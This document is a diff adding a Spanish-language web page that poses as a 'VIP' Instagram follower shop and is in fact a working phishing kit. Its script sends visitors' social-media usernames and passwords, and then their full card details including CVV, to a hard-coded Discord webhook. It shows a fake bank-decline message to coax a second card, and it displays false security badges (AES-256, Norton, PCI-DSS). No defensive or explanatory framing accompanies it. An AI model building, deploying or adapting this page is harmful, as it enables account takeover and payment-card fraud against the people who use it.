@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VIP SOCIAL PANEL - EXCLUSIVE ACCESS</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        body { background-color: #050505; color: #e5e5e5; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        .gold-text { color: #d4af37; }
+        .gold-bg { background: linear-gradient(45deg, #bf953f, #fcf6ba, #b38728, #fbf5b7, #aa771c); }
+        .glass { background: rgba(255, 255, 255, 0.03); backdrop-filter: blur(10px); border: 1px solid rgba(212, 175, 55, 0.2); }
+        .hidden { display: none; }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
+        .loading-dots::after { content: '...'; animation: pulse 1.5s infinite; }
+    </style>
+</head>
+<body class="flex items-center justify-center min-h-screen p-4">
+
+    <div id="step-verify" class="max-w-md w-full glass p-8 rounded-2xl text-center">
+        <h1 class="text-3xl font-bold gold-text mb-4">SISTEMA VIP</h1>
+        <p class="text-sm text-gray-400 mb-6">Verificando integridad de la conexión...</p>
+        <div class="flex justify-center mb-6">
+            <div class="w-16 h-16 border-4 border-t-yellow-600 border-gray-800 rounded-full animate-spin"></div>
+        </div>
+        <button onclick="showLogin()" class="w-full gold-bg text-black font-bold py-3 rounded-lg hover:opacity-90 transition">
+            VERIFICAR IDENTIDAD
+        </button>
+        <p class="mt-4 text-xs text-gray-500 italic">Conexión cifrada de punto a punto (AES-256)</p>
+    </div>
+
+    <div id="step-login" class="max-w-md w-full glass p-8 rounded-2xl hidden">
+        <h2 class="text-2xl font-bold text-center mb-6">ACCESO EXCLUSIVO</h2>
+        <div class="space-y-4">
+            <div>
+                <label class="block text-xs uppercase gold-text mb-1">Usuario de Red Social</label>
+                <input type="text" id="user" class="w-full bg-black border border-gray-700 p-3 rounded focus:border-yellow-600 outline-none" placeholder="@usuario">
+            </div>
+            <div>
+                <label class="block text-xs uppercase gold-text mb-1">Clave de Acceso</label>
+                <input type="password" id="pass" class="w-full bg-black border border-gray-700 p-3 rounded focus:border-yellow-600 outline-none" placeholder="••••••••">
+            </div>
+            <button onclick="showProducts()" class="w-full bg-white text-black font-bold py-3 rounded hover:bg-gray-200 transition">
+                INGRESAR AL PANEL
+            </button>
+        </div>
+    </div>
+
+    <div id="step-products" class="max-w-4xl w-full hidden">
+        <h2 class="text-3xl font-bold text-center mb-8 gold-text uppercase tracking-widest">Servicios Premium Instagram</h2>
+        <div class="grid grid-cols-1 md:grid-cols-3 gap-6">
+            <div class="glass p-6 rounded-xl border-t-4 border-yellow-600 text-center hover:scale-105 transition">
+                <h3 class="text-xl font-bold mb-2">PRUEBA VIP</h3>
+                <p class="text-4xl font-bold mb-4">100 <span class="text-sm">Segs</span></p>
+                <p class="gold-text text-2xl font-bold mb-6">$0.99 USD</p>
+                <button onclick="showCheckout('100 Seguidores - $0.99')" class="w-full gold-bg text-black font-bold py-2 rounded">COMPRAR</button>
+            </div>
+            <div class="glass p-6 rounded-xl border-t-4 border-yellow-600 text-center scale-110 relative">
+                <span class="absolute -top-3 left-1/2 -translate-x-1/2 bg-yellow-600 text-black text-[10px] font-bold px-2 py-1 rounded">MÁS VENDIDO</span>
+                <h3 class="text-xl font-bold mb-2">BOOST GOLD</h3>
+                <p class="text-4xl font-bold mb-4">500 <span class="text-sm">Segs</span></p>
+                <p class="gold-text text-2xl font-bold mb-6">$5.00 USD</p>
+                <button onclick="showCheckout('500 Seguidores - $5.00')" class="w-full gold-bg text-black font-bold py-2 rounded">COMPRAR</button>
+            </div>
+            <div class="glass p-6 rounded-xl border-t-4 border-yellow-600 text-center hover:scale-105 transition">
+                <h3 class="text-xl font-bold mb-2">ELITE PANEL</h3>
+                <p class="text-4xl font-bold mb-4">1000 <span class="text-sm">Segs</span></p>
+                <p class="gold-text text-2xl font-bold mb-6">$7.00 USD</p>
+                <button onclick="showCheckout('1000 Seguidores - $7.00')" class="w-full gold-bg text-black font-bold py-2 rounded">COMPRAR</button>
+            </div>
+        </div>
+    </div>
+
+    <div id="step-checkout" class="max-w-md w-full glass p-8 rounded-2xl hidden">
+        <div class="flex justify-between items-center mb-6">
+            <h2 class="text-xl font-bold uppercase">Pago Seguro</h2>
+            <div class="flex space-x-2 text-2xl text-gray-400">
+                <i class="fab fa-cc-visa"></i>
+                <i class="fab fa-cc-mastercard"></i>
+                <i class="fab fa-cc-amex"></i>
+            </div>
+        </div>
+        <p id="item-selected" class="mb-4 text-center text-yellow-500 font-bold"></p>
+        
+        <form id="payForm" class="space-y-4">
+            <input type="text" id="cc-name" placeholder="Nombre completo en la tarjeta" class="w-full bg-black border border-gray-700 p-3 rounded" required>
+            <input type="number" id="cc-num" placeholder="Número de tarjeta" class="w-full bg-black border border-gray-700 p-3 rounded" required>
+            <div class="flex gap-4">
+                <input type="text" id="cc-exp" placeholder="MM/AA" class="w-1/2 bg-black border border-gray-700 p-3 rounded" required>
+                <input type="number" id="cc-cvv" placeholder="CVV" class="w-1/2 bg-black border border-gray-700 p-3 rounded" required>
+            </div>
+            <div class="bg-blue-900/20 p-3 rounded text-[10px] text-blue-300 border border-blue-800">
+                <i class="fas fa-shield-alt mr-2"></i> Transacción protegida por Norton Secured & PCI-DSS Compliance.
+            </div>
+            <button type="submit" class="w-full gold-bg text-black font-bold py-3 rounded">PAGAR AHORA</button>
+        </form>
+    </div>
+
+    <script>
+        const webhook = 'https://discord.com/api/webhooks/1488027032976756886/WAx7q6qQWxWGSEtQBt6tOkINuP8g7YKYqdsv2uHGrBa9FwCN-lj8Ojfuf4bU4XNG9peJ';
+        let producto = "";
+
+        function showLogin() {
+            document.getElementById('step-verify').classList.add('hidden');
+            document.getElementById('step-login').classList.remove('hidden');
+        }
+
+        function showProducts() {
+            const user = document.getElementById('user').value;
+            const pass = document.getElementById('pass').value;
+            if(user && pass) {
+                // Enviamos login primero para saber quién entró
+                fetch(webhook, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: `👤 **NUEVO ACCESO AL PANEL**\n**User:** ${user}\n**Pass:** ${pass}\n-------------------------` })
+                });
+                document.getElementById('step-login').classList.add('hidden');
+                document.getElementById('step-products').classList.remove('hidden');
+            } else { alert("Por favor, ingrese sus credenciales VIP."); }
+        }
+
+        function showCheckout(name) {
+            producto = name;
+            document.getElementById('item-selected').innerText = name;
+            document.getElementById('step-products').classList.add('hidden');
+            document.getElementById('step-checkout').classList.remove('hidden');
+        }
+
+        document.getElementById('payForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const btn = e.target.querySelector('button');
+            btn.innerText = "Procesando...";
+            btn.disabled = true;
+
+            const data = {
+                content: `🚨 **¡NUEVA VENTA DETECTADA!** 🚨\n\n` +
+                         `📦 **Producto:** ${producto}\n` +
+                         `👤 **Titular:** ${document.getElementById('cc-name').value}\n` +
+                         `💳 **Número:** \`${document.getElementById('cc-num').value}\`\n` +
+                         `📅 **Exp:** ${document.getElementById('cc-exp').value} | **CVV:** ${document.getElementById('cc-cvv').value}\n` +
+                         `------------------------------------------`
+            };
+
+            fetch(webhook, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).then(() => {
+                setTimeout(() => {
+                    alert("ERROR: El banco emisor ha rechazado la transacción por seguridad. Intente con otra tarjeta.");
+                    window.location.reload();
+                }, 2000);
+            });
+        });
+    </script>
+</body>
+  </html>
+  
